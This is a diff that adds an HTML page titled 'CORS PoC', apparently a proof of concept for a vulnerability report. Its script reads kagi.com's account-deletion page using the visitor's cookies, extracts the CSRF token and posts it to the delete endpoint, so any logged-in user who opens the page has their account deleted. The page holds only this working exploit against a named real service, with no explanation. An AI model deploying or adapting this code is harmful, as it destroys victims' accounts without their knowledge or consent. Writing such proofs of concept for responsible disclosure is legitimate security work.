@@ -1,0 +1,21 @@
+<!doctype html><html><head><title>CORS PoC</title></head><body>
+<h1>CORS chain running...</h1><pre id="out">working</pre>
+<script>
+(async () => {
+  const out = document.getElementById('out');
+  try {
+    const page = await fetch('https://kagi.com/settings/delete_account', {credentials:'include'});
+    const html = await page.text();
+    const m = html.match(/name="_csrf" value="([^"]+)"/);
+    if (!m) { out.textContent = 'no token; status='+page.status+' url='+page.url; return; }
+    const res = await fetch('https://kagi.com/user/delete', {
+      method:'POST', credentials:'include',
+      headers:{'Content-Type':'application/x-www-form-urlencoded'},
+      body:'_csrf='+encodeURIComponent(m[1])
+    });
+    const b = await res.text();
+    out.textContent = JSON.stringify({readStatus:page.status, csrfLen:m[1].length, deleteStatus:res.status, deleteUrl:res.url, snippet:b.slice(0,120)});
+  } catch(e) { out.textContent = 'ERR '+String(e); }
+})();
+</script>
+</body></html>
